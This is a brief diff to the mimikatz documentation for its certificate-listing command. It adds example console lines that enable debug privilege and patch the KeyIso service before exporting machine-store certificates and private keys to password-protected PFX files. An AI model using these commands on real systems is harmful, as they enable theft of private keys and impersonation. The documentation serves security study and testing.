@@ -68,6 +68,12 @@ This command lists certificates and properties of theirs keys. It can export cer
 * `/export` - _optional_ - export all certificates to files (public parts in `DER`, private parts in `PFX` files - password protected with: `mimikatz`)
 
 ```
+mimikatz # privilege::debug
+Privilege '20' OK
+
+mimikatz # crypto::cng
+"KeyIso" service patched
+
 mimikatz # crypto::certificates /systemstore:local_machine /store:my /export
  * System Store  : 'local_machine' (0x00020000)
  * Store         : 'my'
